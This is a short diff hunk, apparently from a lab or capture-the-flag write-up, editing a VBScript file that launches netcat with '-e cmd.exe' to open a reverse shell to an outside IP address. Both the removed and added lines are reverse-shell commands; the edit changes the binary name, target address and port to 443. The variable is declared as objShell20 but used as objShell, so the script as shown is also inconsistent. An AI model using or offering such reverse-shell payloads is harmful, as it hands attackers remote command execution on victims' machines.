@@ -5,5 +5,5 @@
 ### type script.vbs
 ----
 Set objShell20= CreateObject("WScript.Shell")
-objShell.Exec("C:\Users\Public\nc64.exe -d 10.6.26.69 4040 -e cmd.exe")
+objShell.Exec("C:\Users\Public\nc.exe -d 10.6.26.44 443 -e cmd.exe")
 ----
